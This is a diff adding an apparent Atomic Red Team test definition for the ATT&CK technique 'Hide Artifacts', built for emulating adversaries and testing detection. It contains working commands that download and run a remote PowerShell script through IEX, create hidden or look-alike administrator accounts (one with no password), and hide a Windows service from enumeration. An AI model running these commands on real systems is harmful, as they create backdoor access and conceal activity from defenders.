@@ -1,0 +1,37 @@
+{
+  "ID": "T1564",
+  "Title": "Hide Artifacts",
+  "Description": "Adversaries hide their tools, payloads, and activity from users and defenders by embedding binaries inside other files, creating deceptively named or visually hidden accounts and services, and abusing utilities to conceal windows or processes.",
+  "atomic_tests": [
+    {
+      "title": "Extract binary files via VBA",
+      "auto_generated_guid": "6afe288a-8a8b-4d33-a629-8d03ba9dad3a",
+      "description": "Uses a Word VBA macro to extract an embedded binary (calc.exe) from inside an OLE object hidden within a document, emulating maldoc payload extraction.",
+      "command": "$macro = [System.IO.File]::ReadAllText(\"PathToAtomicsFolder\\T1564\\src\\T1564-macrocode.txt\")\n$macro = $macro -replace \"aREPLACEMEa\", \"PathToAtomicsFolder\\T1564\\bin\\extractme.bin\"\n[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing)\nInvoke-Maldoc -macroCode \"$macro\" -officeProduct \"Word\" -sub \"Extract\" -NoWrap\n"
+    },
+    {
+      "title": "Create a Hidden User Called \"$\"",
+      "auto_generated_guid": "2ec63cc2-4975-41a6-bf09-dffdfb610778",
+      "description": "Creates a local user account whose username ends in a dollar sign so it appears hidden in some user listings.",
+      "command": "net user $ ATOMIC123! /add /active:yes"
+    },
+    {
+      "title": "Create an \"Administrator \" user (with a space on the end)",
+      "auto_generated_guid": "5bb20389-39a5-4e99-9264-aeb92a55a85c",
+      "description": "Creates a local user account named \"Administrator \" with a trailing space to visually mimic the built-in Administrator account.",
+      "command": "New-LocalUser -Name \"Administrator \" -NoPassword"
+    },
+    {
+      "title": "Create and Hide a Service with sc.exe",
+      "auto_generated_guid": "333c7de0-6fbe-42aa-ac2b-c7e40b18246a",
+      "description": "Creates a Windows service and modifies its security descriptor via sc sdset so it is hidden from Get-Service and sc query enumeration.",
+      "command": "sc.exe create #{service_name} binPath= \"#{executable_command}\"\nsc sdset #{service_name} \"D:(D;;DCLCWPDTSD;;;IU)(D;;DCLCWPDTSD;;;SU)(D;;DCLCWPDTSD;;;BA)(A;;CCLCSWLOCRRC;;;IU)(A;;CCLCSWLOCRRC;;;SU)(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)S:(AU;FA;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;WD)\"\n"
+    },
+    {
+      "title": "Command Execution with NirCmd",
+      "auto_generated_guid": "2748ab4a-1e0b-4cf2-a2b0-8ef765bec7be",
+      "description": "Uses the NirCmd utility to execute an arbitrary hidden command, such as hiding a taskbar element, to perform actions without a visible UI footprint.",
+      "command": "cmd /c \"#{nircmd_location}\" #{command_to_execute}\n"
+    }
+  ]
+}
